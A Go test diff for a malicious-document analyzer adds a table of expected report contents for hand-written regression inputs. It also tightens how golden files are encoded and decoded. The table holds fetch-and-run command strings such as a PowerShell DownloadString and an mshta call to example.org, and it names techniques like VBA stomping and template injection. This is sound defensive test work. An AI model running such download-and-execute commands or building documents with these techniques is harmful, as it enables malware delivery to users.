@@ -14,9 +14,11 @@ package maldoctrace
 //
 //	go test -run TestRegressionCorpus -update .
 //
-// Real samples never go in here: every input is written by hand.
+// Real samples never go in here: every input is written by hand, the binary
+// ones by the code in regression_inputs_test.go.
 
 import (
+	"bytes"
 	"context"
 	"crypto/sha256"
 	"encoding/json"
@@ -35,6 +37,24 @@ import (
 var updateCorpusGolden = flag.Bool("update", false, "rewrite the regression corpus golden files")
 
 const corpusDir = "testdata/regression"
+
+// corpusShows is what the golden file of each input has to hold for the
+// input to exercise its technique: a finding, a command, a payload. A golden
+// written with -update from a broken input (or a broken engine) fails here
+// instead of freezing the mistake.
+var corpusShows = map[string][]string{
+	"doc_vba_stomping.doc":              {"vba_stomping", "http://example.org/stomped.hta"},
+	"docx_altchunk_rtf.docx":            {"altchunk", "template_injection", "http://example.org/t.dotm"},
+	"lnk_padded_arguments.pdf.lnk":      {"lnk_padded_arguments", "lnk_icon_spoofing", "Write-Host hi"},
+	"pdf_openaction.pdf":                {"pdf_auto_action", "http://example.org/landing"},
+	"rtf_equation_destination_junk.rtf": {"equation_editor_exploit"},
+	"vba_macro_shell.bas":               {"DownloadString('http://example.org/a.ps1')"},
+	"vba_selfmod_vbe.bas":               {"vba_code_modification", "cmd.exe /c echo stage2"},
+	"vbs_loader.vbs":                    {"PowerShell EncodedCommand", "http://example.org/loader.txt"},
+	"vbs_second_stage.vbs":              {"wscript.exe stage.vbs", "script_stage"},
+	"xls_ole2link.xls":                  {"external_ole", "http://example.org/payload.hta"},
+	"xls_velvetsweatshop_xlm.xls":       {"hidden_macrosheet", "mshta http://example.org/a.hta"},
+}
 
 // corpusGolden is the part of a report the corpus pins. Anything timing
 // dependent (duration, storage times) stays out.
@@ -129,6 +149,17 @@ func corpusGoldenOf(r *report.Report) corpusGolden {
 	return g
 }
 
+// corpusJSON is the text of a golden file. <, > and & stay as they are:
+// commands are full of them and the file is meant to be read.
+func corpusJSON(g corpusGolden) ([]byte, error) {
+	var b bytes.Buffer
+	enc := json.NewEncoder(&b)
+	enc.SetEscapeHTML(false)
+	enc.SetIndent("", "  ")
+	err := enc.Encode(g)
+	return b.Bytes(), err
+}
+
 // TestRegressionCorpus runs every input in testdata/regression and diffs the
 // result against its golden file.
 func TestRegressionCorpus(t *testing.T) {
@@ -160,13 +191,30 @@ func TestRegressionCorpus(t *testing.T) {
 
 			got := corpusGoldenOf(AnalyzeFromBytes(context.Background(), data, path, Options{}))
 
+			shows := corpusShows[name]
+			if len(shows) == 0 {
+				t.Errorf("no entry in corpusShows: say what the golden file of %s must hold", name)
+			}
+			if gotJSON, err := corpusJSON(got); err != nil {
+				t.Fatalf("encode report: %v", err)
+			} else {
+				for _, want := range shows {
+					if !strings.Contains(string(gotJSON), want) {
+						t.Errorf("the report does not show %q, the technique this input is for:\n%s", want, gotJSON)
+					}
+				}
+			}
+			if t.Failed() {
+				return // do not write or compare a golden of something else
+			}
+
 			goldenPath := path + ".golden.json"
 			if *updateCorpusGolden {
-				b, err := json.MarshalIndent(got, "", "  ")
+				b, err := corpusJSON(got)
 				if err != nil {
 					t.Fatalf("encode golden: %v", err)
 				}
-				if err := os.WriteFile(goldenPath, append(b, '\n'), 0o644); err != nil {
+				if err := os.WriteFile(goldenPath, b, 0o644); err != nil {
 					t.Fatalf("write golden: %v", err)
 				}
 				return
@@ -177,11 +225,13 @@ func TestRegressionCorpus(t *testing.T) {
 				t.Fatalf("no golden file %s: run `go test -run TestRegressionCorpus -update .` and review the diff", goldenPath)
 			}
 			var want corpusGolden
-			if err := json.Unmarshal(b, &want); err != nil {
+			dec := json.NewDecoder(bytes.NewReader(b))
+			dec.DisallowUnknownFields()
+			if err := dec.Decode(&want); err != nil {
 				t.Fatalf("decode %s: %v", goldenPath, err)
 			}
 			if !reflect.DeepEqual(got, want) {
-				gotJSON, _ := json.MarshalIndent(got, "", "  ")
+				gotJSON, _ := corpusJSON(got)
 				t.Fatalf("report changed for %s\nwant: %s\ngot:  %s\nif the new behaviour is intended, refresh with `go test -run TestRegressionCorpus -update .`", name, b, gotJSON)
 			}
 		})
